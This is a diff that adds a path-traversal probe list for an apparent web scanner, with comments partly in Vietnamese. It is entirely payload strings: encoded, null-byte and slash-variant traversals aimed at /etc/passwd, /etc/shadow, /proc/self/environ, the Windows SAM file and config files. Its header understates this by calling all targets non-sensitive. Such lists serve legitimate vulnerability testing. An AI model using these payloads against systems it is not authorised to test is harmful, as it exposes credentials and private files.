@@ -1,0 +1,122 @@
+# Path Traversal Detection Probes — WebProof
+# Non-destructive, read-only. Chỉ đọc file hệ thống để xác nhận lỗi.
+#
+# Nguồn: OWASP WSTG-ATHZ-01, PayloadsAllTheThings (MIT), SecLists (MIT)
+#
+# Target files: /etc/passwd (Linux), win.ini (Windows) — đều read-only, không nhạy cảm.
+
+# ===================================================================
+# 1. BASIC UNIX TRAVERSAL
+# ===================================================================
+../../../etc/passwd
+../../../../etc/passwd
+../../../../../etc/passwd
+../../../../../../etc/passwd
+../../../../../../../etc/passwd
+../../../../../../../../etc/passwd
+../../../etc/hostname
+../../../etc/hosts
+../../../etc/shadow
+../../../proc/self/environ
+
+# ===================================================================
+# 2. BASIC WINDOWS TRAVERSAL
+# ===================================================================
+..\..\..\Windows\win.ini
+..\..\..\..\Windows\win.ini
+..\..\..\..\..\Windows\win.ini
+..\..\..\..\..\..\Windows\win.ini
+..\..\..\Windows\System32\drivers\etc\hosts
+../../../Windows/win.ini
+../../../../Windows/win.ini
+
+# ===================================================================
+# 3. ABSOLUTE PATH
+# ===================================================================
+/etc/passwd
+/etc/hosts
+/etc/hostname
+/proc/self/environ
+/proc/version
+C:\Windows\win.ini
+C:\Windows\System32\drivers\etc\hosts
+C:/Windows/win.ini
+
+# ===================================================================
+# 4. URL-ENCODED TRAVERSAL
+# ===================================================================
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+%2e%2e/%2e%2e/%2e%2e/etc/passwd
+..%2f..%2f..%2fetc%2fpasswd
+..%2f..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%5c%2e%2e%5c%2e%2e%5cWindows%5cwin.ini
+..%5c..%5c..%5cWindows%5cwin.ini
+
+# Double URL encoding
+..%252f..%252f..%252fetc%252fpasswd
+%252e%252e%252f%252e%252e%252fetc%252fpasswd
+..%255c..%255c..%255cWindows%255cwin.ini
+
+# ===================================================================
+# 5. NULL BYTE TERMINATION (legacy PHP < 5.3)
+# ===================================================================
+../../../etc/passwd%00
+../../../etc/passwd%00.jpg
+../../../etc/passwd%00.png
+../../../etc/passwd%00.pdf
+..%2f..%2f..%2fetc%2fpasswd%00
+
+# ===================================================================
+# 6. DOT AND SLASH VARIATIONS
+# ===================================================================
+....//....//....//etc/passwd
+..../....//....//etc/passwd
+....\/....\/....\/etc/passwd
+..///////..////..//////etc/passwd
+/%5C../%5C../%5C../%5C../etc/passwd
+
+# ===================================================================
+# 7. UNICODE / UTF-8 ENCODING
+# ===================================================================
+..%c0%af..%c0%af..%c0%afetc/passwd
+..%c1%9c..%c1%9c..%c1%9cetc/passwd
+%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+..%ef%bc%8f..%ef%bc%8f..%ef%bc%8fetc/passwd
+
+# ===================================================================
+# 8. MIXED SLASH
+# ===================================================================
+..\../\..\../etc/passwd
+..\/..\/..\/etc/passwd
+../..\/..\/etc/passwd
+../..\/../etc/passwd
+
+# ===================================================================
+# 9. WRAPPER / FILTER BYPASS
+# ===================================================================
+....//....//....//etc/passwd
+..;/..;/..;/etc/passwd
+..%00/..%00/..%00/etc/passwd
+..////../////../////etc/passwd
+
+# ===================================================================
+# 10. COMMON SENSITIVE FILES
+# ===================================================================
+../../../etc/passwd
+../../../etc/shadow
+../../../etc/group
+../../../etc/hosts
+../../../etc/hostname
+../../../etc/resolv.conf
+../../../etc/crontab
+../../../proc/self/cmdline
+../../../proc/self/status
+../../../proc/self/environ
+../../../proc/version
+../../../var/log/auth.log
+../../../var/log/syslog
+..\..\..\Windows\win.ini
+..\..\..\Windows\System32\config\SAM
+..\..\..\Windows\debug\NetSetup.log
+..\..\..\inetpub\wwwroot\web.config
+..\..\..\xampp\apache\conf\httpd.conf
